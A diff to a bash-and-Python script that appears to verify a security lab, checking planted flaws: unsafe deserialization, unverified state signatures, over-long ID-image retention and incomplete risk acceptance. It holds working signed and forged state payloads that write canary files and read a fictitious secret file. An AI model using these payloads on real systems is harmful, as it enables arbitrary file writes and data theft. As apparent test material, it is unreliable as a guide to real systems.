@@ -26,18 +26,45 @@ if [[ "$ready_ok" -ne 1 ]]; then
   exit 1
 fi
 
-canary_exists() {  # $1 = カナリアのキー
-  docker compose exec -T api python3 -c "import pathlib,sys; sys.exit(0 if pathlib.Path('/app/data/cache/'+sys.argv[1]+'.txt').is_file() else 1)" "$1"
+# コンテナの中のファイルの有無。present（ある）／absent（無い）／error（確かめられない）を出力する。
+# 判定用の Python は「ある＝0／無い＝3」を返し、それ以外（exec の失敗など）は error として扱う。
+file_state() {  # $1 = /app/data からの相対パス
+  local rc=0
+  docker compose exec -T api python3 -c "import pathlib,sys; sys.exit(0 if pathlib.Path('/app/data/'+sys.argv[1]).is_file() else 3)" "$1" >/dev/null 2>&1 || rc=$?
+  case "$rc" in
+    0) echo present ;;
+    3) echo absent ;;
+    *) echo error ;;
+  esac
 }
+
+canary_state() {  # $1 = カナリアのキー
+  file_state "cache/$1.txt"
+}
+
+unscorable() {
+  echo "ERROR: $1" >&2
+  echo "Run this script from the lab directory against the Compose project that started the lab (no '-p')." >&2
+  exit 2
+}
+
+if [[ "$(file_state demo_secret.txt)" == "error" ]]; then
+  unscorable "'docker compose exec -T api python3' did not work in $(pwd); cannot inspect the api container"
+fi
 
 echo "=== [1] Layer 1 (safe_deserialization): the copy path restores non-form types with no allowlist ==="
 CANARY1="rc1-$RANDOM$RANDOM"
 CANARY2="rc2-$RANDOM$RANDOM"
 export CANARY1 CANARY2
-if canary_exists "$CANARY1" || canary_exists "$CANARY2"; then
-  echo "ERROR: canary file already present before the run (restart with 'docker compose down -v && docker compose up -d --build')" >&2
-  exit 1
-fi
+for c in "$CANARY1" "$CANARY2"; do
+  case "$(canary_state "$c")" in
+    absent) ;;
+    present)
+      echo "ERROR: canary file already present before the run (restart with 'docker compose down -v && docker compose up -d --build')" >&2
+      exit 1 ;;
+    *) unscorable "could not check canary ${c} before the run" ;;
+  esac
+done
 python3 - <<'PY'
 import base64, hashlib, hmac, json, os, sys, urllib.error, urllib.request
 
@@ -60,9 +87,9 @@ def post_state(token, signature):
                                  headers={"X-Legacy-State": token, "X-Legacy-State-Signature": signature})
     try:
         with urllib.request.urlopen(req, timeout=5) as r:
-            return r.status
+            return r.status, r.read().decode("utf-8", "replace")
     except urllib.error.HTTPError as e:
-        return e.code
+        return e.code, e.read().decode("utf-8", "replace")
 
 
 def payload(canary):
@@ -77,16 +104,48 @@ def payload(canary):
 # L1：正しく署名した状態でも、form 以外の型が復元の途中で動く（許可リストが無い）。
 # 署名を正しく付けることで、署名の検証（層2）とは独立に、型の許可リストの有無だけを確かめる。
 tok1 = encode(payload(C1))
-st = post_state(tok1, sign(tok1))
+st, _ = post_state(tok1, sign(tok1))
 if st >= 500:
     sys.exit(f"FAIL: unexpected server error on a validly signed state (HTTP {st})")
-print(f"  signed state with a non-form type accepted (HTTP {st})")
+print(f"  signed state with a non-form type (ops.CacheWrite) -> HTTP {st}")
 PY
-if ! canary_exists "$CANARY1"; then
-  echo "FAIL: Layer 1 not reproduced (a validly signed non-form type did not write its canary)" >&2
-  exit 1
-fi
+case "$(canary_state "$CANARY1")" in
+  present) ;;
+  absent)
+    echo "FAIL: Layer 1 not reproduced (a validly signed non-form type did not write its canary)" >&2
+    exit 1 ;;
+  *) unscorable "could not check canary ${CANARY1}" ;;
+esac
 echo "REPRODUCED Layer 1: a non-form type ran during restore (no type allowlist); canary ${CANARY1} written"
+python3 - <<'PY'
+import base64, hashlib, hmac, json, os, sys, urllib.error, urllib.request
+
+BASE, KEY = os.environ["BASE_URL"], os.environ["STATE_KEY"]
+PREFIX = "LSF1."
+
+
+def encode(tree):
+    raw = json.dumps(tree, separators=(",", ":")).encode()
+    return PREFIX + base64.urlsafe_b64encode(raw).decode().rstrip("=")
+
+
+# 部品同梱の読み込み型（ops.Include）を area に入れると、架空の秘密ファイルの中身が応答に出る
+tok = encode({"@type": "form.SearchState", "fields": {
+    "area": {"@type": "ops.Include", "fields": {"path": "demo_secret.txt"}},
+    "paging": {"@type": "form.Paging", "fields": {"page": 1, "size": 2}},
+}})
+sig = hmac.new(KEY.encode(), tok.encode(), hashlib.sha256).hexdigest()
+req = urllib.request.Request(BASE + "/legacy/stations/next", method="POST",
+                             headers={"X-Legacy-State": tok, "X-Legacy-State-Signature": sig})
+try:
+    with urllib.request.urlopen(req, timeout=5) as r:
+        st, body = r.status, r.read().decode("utf-8", "replace")
+except urllib.error.HTTPError as e:
+    st, body = e.code, e.read().decode("utf-8", "replace")
+if st != 200 or "DEMO-SECRET" not in body:
+    sys.exit(f"FAIL: Layer 1 not reproduced (a validly signed ops.Include did not reflect the fictitious secret file; HTTP {st})")
+print("REPRODUCED Layer 1: a validly signed ops.Include read the fictitious demo_secret.txt and its text came back in the response")
+PY
 
 echo "=== [2] Layer 2 (state_signature): the copy path accepts state without verifying the signature ==="
 python3 - <<'PY'
@@ -132,15 +191,20 @@ if st >= 500:
     sys.exit(f"FAIL: unexpected server error on a forged-signature state (HTTP {st})")
 print(f"  forged-signature state accepted (HTTP {st})")
 PY
-if ! canary_exists "$CANARY2"; then
-  echo "FAIL: Layer 2 not reproduced (a forged-signature state did not reach the restore path)" >&2
-  exit 1
-fi
+case "$(canary_state "$CANARY2")" in
+  present) ;;
+  absent)
+    echo "FAIL: Layer 2 not reproduced (a forged-signature state did not reach the restore path)" >&2
+    exit 1 ;;
+  *) unscorable "could not check canary ${CANARY2}" ;;
+esac
 echo "REPRODUCED Layer 2: unsigned/forged state reaches restore (no signature verification); canary ${CANARY2} written"
 
 echo "=== [3] Layer 3 (retention_separation): id image and license number kept in one row for 7 years ==="
 RC_LICENSE="LAB-DL-RC$RANDOM$RANDOM"
-export RC_LICENSE
+RC_MEMBER_FILE="$(mktemp)"
+trap 'rm -f "$RC_MEMBER_FILE"' EXIT
+export RC_LICENSE RC_MEMBER_FILE
 python3 - <<'PY'
 import datetime as dt, json, os, sys, urllib.error, urllib.request
 
@@ -173,6 +237,8 @@ st, m = call("POST", "/api/members", payload={
 if st != 201 or not isinstance(m, dict) or "token" not in m:
     sys.exit(f"FAIL: could not register a member for the retention probe (HTTP {st} {m})")
 tok = m["token"]
+with open(os.environ["RC_MEMBER_FILE"], "w", encoding="utf-8") as f:
+    f.write(str(int(m["member_id"])))
 st, _ = call("GET", "/api/me/id-image", tok)
 if st != 200:
     sys.exit(f"FAIL: the member's id image is not available right after signup (HTTP {st})")
@@ -188,17 +254,32 @@ if st != 200:
     sys.exit(f"FAIL: retention run failed (HTTP {st} {r})")
 print("  retention run at withdrawal+40 days completed")
 PY
-# この会員の行が退会40日後も画像ごと丸ごと残っていることを DB で直接確かめる
-state="$(docker compose exec -T db psql -U postgres -d lab_portal -t -A -c \
-  "SELECT coalesce((SELECT id_image_path FROM members WHERE license_no = '${RC_LICENSE}'), 'NO_ROW');")"
-if [[ "$state" == "NO_ROW" || -z "$state" ]]; then
-  echo "FAIL: the member withdrawn 40 days ago was already removed on main (unexpected)" >&2
+# この会員の行が退会40日後も画像ごと丸ごと残っていることを DB で直接確かめる（会員番号で引く）
+RC_MEMBER="$(cat "$RC_MEMBER_FILE")"
+if ! [[ "$RC_MEMBER" =~ ^[0-9]+$ ]]; then
+  echo "FAIL: could not read the member id of the retention probe" >&2
   exit 1
 fi
-if ! docker compose exec -T api python3 -c "import pathlib,sys; sys.exit(0 if pathlib.Path('/app/data/'+sys.argv[1]).is_file() else 1)" "$state"; then
-  echo "FAIL: the id image was already deleted 40 days after withdrawal on main (unexpected)" >&2
+row="$(docker compose exec -T db psql -U postgres -d lab_portal -v ON_ERROR_STOP=1 -t -A -F '|' -c \
+  "SELECT coalesce(id_image_path, 'NULL_PATH'), coalesce(license_no, 'NULL_LIC') FROM members WHERE member_id = ${RC_MEMBER};")" \
+  || unscorable "could not query the db container"
+state="${row%%|*}"
+lic="${row#*|}"
+if [[ -z "$row" || "$state" == "NULL_PATH" ]]; then
+  echo "FAIL: the member withdrawn 40 days ago lost the image path or the row on main (unexpected)" >&2
   exit 1
 fi
+if [[ "$lic" != "$RC_LICENSE" ]]; then
+  echo "FAIL: the license number is no longer on the member row 40 days after withdrawal on main (unexpected)" >&2
+  exit 1
+fi
+case "$(file_state "$state")" in
+  present) ;;
+  absent)
+    echo "FAIL: the id image was already deleted 40 days after withdrawal on main (unexpected)" >&2
+    exit 1 ;;
+  *) unscorable "could not check the id image file ${state}" ;;
+esac
 echo "REPRODUCED Layer 3: 40 days after withdrawal the id image (${state}) and the license number are still kept in one member row (7-year rule, no per-item separation)"
 
 echo "=== [4] Layer 4 (risk_governance): a legacy component stays in use with an incomplete risk acceptance ==="
@@ -230,10 +311,11 @@ legacy = next((c for c in comps["components"] if c["component"] == "legacy-state
 if not legacy or not legacy["in_use"]:
     sys.exit(f"FAIL: expected the legacy component to be in use on main ({legacy})")
 accs = legacy["risk_acceptances"]
-compliant = [a for a in accs if a.get("expires_on") and a.get("compensating_control") and a.get("approver_role") != "system_dept"]
+compliant = [a for a in accs if a.get("expires_on") and (a.get("compensating_control") or "").strip()
+             and a.get("approver_role") == "executive_board" and (a.get("approved_by") or "").strip()]
 if compliant:
     sys.exit(f"FAIL: expected only incomplete risk acceptances on main, found a complete one ({compliant})")
-print("  legacy-state is in use with no complete risk acceptance (no expiry / no compensating control / approved only by the system dept)")
+print("  legacy-state is in use with no complete risk acceptance (no expiry / no compensating control / no executive approval)")
 
 # 期限も代替措置も承認者も無いリスク受容を足せてしまう
 st, r = call("POST", "/api/admin/risk-acceptances", OP, {"component": "legacy-state", "approver_role": "system_dept"})
